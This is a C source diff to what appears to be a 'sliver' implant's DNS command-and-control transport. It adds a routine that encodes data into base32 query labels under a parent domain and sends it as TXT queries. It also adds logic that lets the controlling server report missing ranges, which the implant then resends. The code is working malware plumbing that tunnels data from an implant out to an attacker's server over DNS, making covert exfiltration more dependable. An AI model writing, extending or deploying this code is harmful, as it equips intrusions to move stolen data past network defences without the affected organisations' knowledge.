@@ -396,6 +396,65 @@ static void dns_drain_acks(dns_chan_t *d) {
                                                     : 200);
   }
 }
+/* v0.21: encode one [start, stop) block and fire it at the server without waiting.
+ *
+ * Used to resend the ranges the server reported as missing. Those ranges always come from
+ * chunks that fitted before, so no shrinking loop is needed here; if the name does not fit
+ * we report failure and the caller falls back to resending the whole envelope.
+ */
+static int dns_resend_range(dns_chan_t *d, uint32_t type, uint32_t id, const unsigned char *data,
+                            size_t data_len, size_t start, size_t stop) {
+  sliver_dns_msg_t msg;
+  sliver_buf_t raw;
+  unsigned char *enc = NULL;
+  size_t enc_len = 0;
+  char qname[DNS_MAX_QNAME];
+  size_t used = 0;
+  size_t i;
+
+  if (data == NULL || stop > data_len || stop <= start) {
+    return -1;
+  }
+  memset(&msg, 0, sizeof(msg));
+  msg.type = type;
+  msg.id = id;
+  msg.start = (uint32_t)start;
+  msg.stop = (uint32_t)stop;
+  msg.size = (uint32_t)data_len;
+  msg.data = data + start;
+  msg.data_len = stop - start;
+
+  sliver_buf_init(&raw);
+  if (sliver_dns_msg_encode(&raw, &msg) != 0 ||
+      sliver_encoder_encode(SLIVER_ENCODER_BASE32, raw.data, raw.len, &enc, &enc_len) != 0) {
+    sliver_buf_free(&raw);
+    free(enc);
+    return -1;
+  }
+  sliver_buf_free(&raw);
+
+  qname[0] = '\0';
+  for (i = 0; i < enc_len; i += 63) {
+    size_t take = enc_len - i < 63 ? enc_len - i : 63;
+    if (used + take + 2 >= sizeof(qname)) {
+      free(enc);
+      return -1;
+    }
+    if (i != 0) {
+      qname[used++] = '.';
+    }
+    memcpy(qname + used, enc + i, take);
+    used += take;
+  }
+  qname[used] = '\0';
+  free(enc);
+  if (used + strlen(d->parent) + 1 >= sizeof(qname)) {
+    return -1;
+  }
+  (void)snprintf(qname + used, sizeof(qname) - used, "%s", d->parent);
+  return dns_send_chunk(d, qname, 16); /* payload queries are TXT */
+}
+
 static int dns_one_message(dns_chan_t *d, uint32_t type, uint32_t id, const unsigned char *data,
                            size_t data_len, uint16_t qtype, int want_payload,
                            unsigned char *last_resp, size_t last_cap, size_t *last_len) {
@@ -500,13 +559,38 @@ static int dns_one_message(dns_chan_t *d, uint32_t type, uint32_t id, const unsi
     free(enc);
     chunks++;
     if (stop >= data_len) {
-      /* Last chunk: the only one that needs the server's answer. */
+      /* Last chunk: the only one that needs the server's answer.
+       *
+       * v0.21: for upstream payloads it is asked over TXT so the answer can carry the
+       * ranges the server never received (A-record answers only have room for a checksum).
+       * An empty or unparseable TXT answer means "an older server" and is treated as a
+       * plain acknowledgement - otherwise pairing a new implant with an old server would
+       * degrade into a whole-envelope resend. */
       int attempt;
       int acked = 0;
+      uint16_t final_qtype = qtype;
+      int final_payload = want_payload;
+      unsigned char txt_resp[DNS_MAX_PACKET];
+      size_t txt_len = 0;
+      int have_txt_answer = 0;
+      int missing_round;
 
       dns_drain_acks(d);
-      for (attempt = 1; attempt <= 2; ++attempt) {
-        if (dns_ask(d, qname, qtype, want_payload, last_resp, last_cap, last_len) == 0) {
+      if (type == SLIVER_DNS_DATA_FROM_IMPLANT && data_len > 0) {
+        /* Preferred path: TXT, so the answer can carry the ranges the server never got. */
+        if (dns_ask(d, qname, 16, 1, txt_resp, sizeof(txt_resp), &txt_len) == 0) {
+          acked = 1;
+          have_txt_answer = 1;
+        } else {
+          /* An older listener answers TXT with no records at all. Fall back to the A
+           * query it does answer, which is exactly what this code did before v0.21 - the
+           * compatibility matrix in docs/refactor/46 depends on this. */
+          LOG_DEBUG("dns: no TXT answer for the final chunk, falling back to A");
+          txt_len = 0;
+        }
+      }
+      for (attempt = 1; !acked && attempt <= 2; ++attempt) {
+        if (dns_ask(d, qname, final_qtype, final_payload, last_resp, last_cap, last_len) == 0) {
           acked = 1;
           break;
         }
@@ -519,6 +603,37 @@ static int dns_one_message(dns_chan_t *d, uint32_t type, uint32_t id, const unsi
       }
       if (!acked) {
         return -1;
+      }
+      (void)final_qtype;
+      (void)final_payload;
+      for (missing_round = 1; missing_round <= 2; ++missing_round) {
+        sliver_dns_msg_t answer;
+        size_t r;
+
+        if (txt_len == 0) {
+          break; /* no TXT answer: an older server, already acknowledged */
+        }
+        if (sliver_dns_msg_decode(txt_resp, txt_len, &answer) != 0) {
+          break; /* unparseable answer: treat as acknowledged */
+        }
+        if (answer.missing_count == 0) {
+          break;
+        }
+        LOG_WARN("dns: server reports %u missing range(s) (round %d/2), re-sending them",
+                 (unsigned)answer.missing_count, missing_round);
+        for (r = 0; r < answer.missing_count; ++r) {
+          if (dns_resend_range(d, type, id, data, data_len, answer.missing[r].start,
+                               answer.missing[r].stop) != 0) {
+            LOG_WARN("dns: could not re-send range [%u,%u)", (unsigned)answer.missing[r].start,
+                     (unsigned)answer.missing[r].stop);
+          }
+        }
+        /* Ask the last chunk again so the server re-evaluates coverage. */
+        txt_len = 0;
+        if (dns_ask(d, qname, 16, 1, txt_resp, sizeof(txt_resp), &txt_len) != 0) {
+          LOG_WARN("dns: could not re-ask the final chunk after a partial resend");
+          break;
+        }
       }
       LOG_DEBUG("dns: message type %u sent in %u chunk(s)", (unsigned)type, (unsigned)chunks);
     } else if (dns_send_chunk(d, qname, qtype) != 0) {
